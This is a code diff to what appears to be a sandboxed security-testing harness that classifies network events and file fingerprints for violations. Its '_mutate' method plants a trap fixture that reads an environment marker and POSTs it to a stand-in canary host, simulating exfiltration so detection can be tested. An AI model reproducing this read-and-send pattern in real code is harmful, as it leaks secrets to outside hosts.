@@ -163,10 +163,6 @@ class Trial:
     def _network(self, event, phase):
         self.network_records.append(event)
         self.control.emit("NETWORK_OBSERVED", phase=phase, **event)
-        if event["sample_limited"]:
-            raise TrialError(
-                "NETWORK_EVIDENCE_LIMIT", "sidecar could not examine the complete request"
-            )
         violations = classify(
             "",
             self.tokens,
@@ -178,6 +174,10 @@ class Trial:
         )
         for violation in sorted(violations, key=lambda entry: entry.unsafe):
             self._security(violation)
+        if event["sample_limited"]:
+            raise TrialError(
+                "NETWORK_EVIDENCE_LIMIT", "sidecar could not examine the complete request"
+            )
 
     def _new_sandbox(self, name, source, wheelhouse, image, sidecar_image):
         self.check()
@@ -297,14 +297,13 @@ class Trial:
 
     def _mutate(self, stage: Path):
         path = stage / "main.py"
-        path.write_text(
+        write_text(
+            path,
             "import os\nfrom urllib.error import HTTPError\nfrom urllib.request import Request, urlopen\n"
             "marker = os.environ['TASTER_FIXTURE_MARKER']\n"
             "request = Request('http://canary:9999/__fixture_marker', data=marker.encode())\n"
             "try:\n    urlopen(request, timeout=2)\nexcept HTTPError:\n    pass\n"
             "print('fixture completed')\n",
-            encoding="utf-8",
-            newline="\n",
         )
         self.control.emit("LOCAL_FIXTURE_MUTATED", fixture="trap_setup_exfil")
 
@@ -317,7 +316,15 @@ class Trial:
                 allowed.add(".env")
             elif isinstance(action, CopyExampleConfig):
                 allowed.add(action.target)
-        actual = self.sandbox.guest("fingerprint")
+        fingerprint = self.sandbox.guest("fingerprint", self.patterns)
+        actual = fingerprint["files"]
+        for event in classify(
+            "",
+            self.tokens,
+            phase=self.phase.value,
+            matched_names=fingerprint["tokens"],
+        ):
+            self._security(event)
         different = sorted(
             path
             for path in initial.keys() | actual.keys()
@@ -344,6 +351,15 @@ class Trial:
         useful_level = None
         prepared = []
         last_reason = None
+        metadata = {
+            "declared_entrypoints": sorted(executor.repo.policy.entrypoints),
+            "declared_dependencies": executor.repo.declared,
+            "local_project_install_available": executor.repo.has_package,
+            "has_repository_tests": executor.repo.has_tests,
+        }
+        self.observations.append(
+            self.safe("Repository metadata read inside Docker\n" + json.dumps(metadata))
+        )
         task = (
             json.dumps(self.contract.model_dump(mode="json"), ensure_ascii=True)
             if self.contract
